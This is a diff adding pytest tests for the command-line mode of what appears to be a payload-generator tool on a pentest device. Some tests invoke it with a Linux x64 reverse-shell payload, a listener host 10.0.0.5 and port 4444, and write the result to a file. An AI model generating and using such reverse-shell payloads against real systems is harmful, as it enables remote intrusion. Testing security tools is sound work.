@@ -885,3 +885,57 @@ def test_render_all_states_do_not_raise(tool, ctx, state, setup):
     draw = ScaledDraw(img)
     tool.render(draw, img)
     tool.deinit(ctx)
+
+
+# ---------------------------------------------------------------------------
+# CLI support (Track 2: cli_params / cli_run)
+# ---------------------------------------------------------------------------
+
+def test_cli_params_match_on_device_params(tool):
+    keys = {p.key for p in tool.cli_params}
+    assert keys == {"payload", "lhost", "lport", "format", "outfile"}
+
+
+def test_cli_run_rejects_when_already_running(tool, ctx):
+    tool.init(ctx)
+    tool._worker = _threading.Thread(target=lambda: time.sleep(1), daemon=True)
+    tool._worker.start()
+    try:
+        events = []
+        tool.cli_run(ctx, {}, events.append, lambda: False)
+        assert any("already running" in e["text"] for e in events if e["type"] == "line")
+    finally:
+        tool._worker.join()
+
+
+def test_cli_run_generates_payload_to_outfile(tool, ctx):
+    with tempfile.TemporaryDirectory() as tmpdir:
+        outfile = str(Path(tmpdir) / "payload.bin")
+        events = []
+        tool.cli_run(
+            ctx,
+            {"payload": "linux/x64/shell_reverse_tcp", "lhost": "10.0.0.5", "lport": 4444,
+             "format": "raw", "outfile": outfile},
+            events.append,
+            lambda: False,
+        )
+        assert Path(outfile).exists()
+        result = next(e for e in events if e["type"] == "result")
+        assert result["data"]["outfile"] == outfile
+        assert result["data"]["error"] is None
+
+
+def test_cli_run_reports_error_for_reverse_without_lhost(tool, ctx):
+    with tempfile.TemporaryDirectory() as tmpdir:
+        outfile = str(Path(tmpdir) / "payload.bin")
+        events = []
+        tool.cli_run(
+            ctx,
+            {"payload": "linux/x64/shell_reverse_tcp", "lhost": "", "lport": 4444,
+             "format": "raw", "outfile": outfile},
+            events.append,
+            lambda: False,
+        )
+        result = next(e for e in events if e["type"] == "result")
+        assert result["data"]["error"] is not None
+        assert "LHOST" in result["data"]["error"]
